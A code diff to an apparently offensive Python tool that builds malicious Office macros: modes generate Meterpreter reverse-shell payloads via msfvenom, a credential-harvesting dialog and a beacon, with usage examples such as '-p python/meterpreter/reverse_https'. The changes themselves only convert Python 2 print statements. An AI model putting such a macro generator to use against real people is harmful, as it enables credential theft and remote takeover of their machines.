@@ -151,7 +151,7 @@ def meterpreter_payload(lhost, lport, payload, options):
   logging.info("Generating payload with msfvenom: %s (%s) %s:%s", lhost, lport, payload, options)
   path = find_msfvenom()
   if not path:
-    print "Can't find msfvenom. Exiting..."
+    print("Can't find msfvenom. Exiting...")
     exit()
 
   outfile = "%s_%s_%s.py" % (lhost, lport, payload.replace("/", "-"))
@@ -280,7 +280,7 @@ def gen_meterpreter(lhost, lport, payload, opts, macro, random):
     str = escape_vba(str)
     str = gen_macro(str, random)
     out = lhost + "_" + lport + "_" + "_" + payload.replace("/", "-") + ".macro" 
-    print "Saved macro as:%s" % out
+    print("Saved macro as:%s" % out)
     write_macro(out, str)
   return str
 
@@ -302,7 +302,7 @@ def gen_grantaccesstomultiplefiles(lhost, lport, payload, opts, random):
   str = escape_vba(str)
   str = gen_macro(str, random, user_gen)
   out = lhost + "_" + lport + "_" + "_" + payload.replace("/", "-") + ".macro" 
-  print "Saved macro as:%s" % out
+  print("Saved macro as:%s" % out)
   write_macro(out, str)
   return str
 
@@ -344,20 +344,20 @@ def main():
   if args.mode:
     logging.info("payload type:%s" % args.mode)
     if args.mode == "beacon":
-      print gen_beacon_template(args.lhost, args.random)
+      print(gen_beacon_template(args.lhost, args.random))
     elif args.mode == "creds":
-      print gen_dialog_payload(args.lhost, args.macro, args.random, args.title, args.msg, args.icon)
+      print(gen_dialog_payload(args.lhost, args.macro, args.random, args.title, args.msg, args.icon))
     elif args.mode == "meterpreter":
       if args.payload:
-        print gen_meterpreter(args.lhost, args.lport, args.payload, args.opts, args.macro, args.random)
+        print(gen_meterpreter(args.lhost, args.lport, args.payload, args.opts, args.macro, args.random))
       else:
-        print "This attack mode requires the payload type (-p). Ex. -p python/meterpreter/reverse_https"
+        print("This attack mode requires the payload type (-p). Ex. -p python/meterpreter/reverse_https")
         sys.exit(1)
     elif args.mode == "meterpreter-grant":
       if args.payload:
-        print gen_grantaccesstomultiplefiles(args.lhost, args.lport, args.payload, args.opts, args.random)
+        print(gen_grantaccesstomultiplefiles(args.lhost, args.lport, args.payload, args.opts, args.random))
       else:
-        print "This attack mode requires a payload type (-p). Ex: -p python/meterpreter/reverse_https"
+        print("This attack mode requires a payload type (-p). Ex: -p python/meterpreter/reverse_https")
         sys.exit(1)
     else:
       parser.print_help()
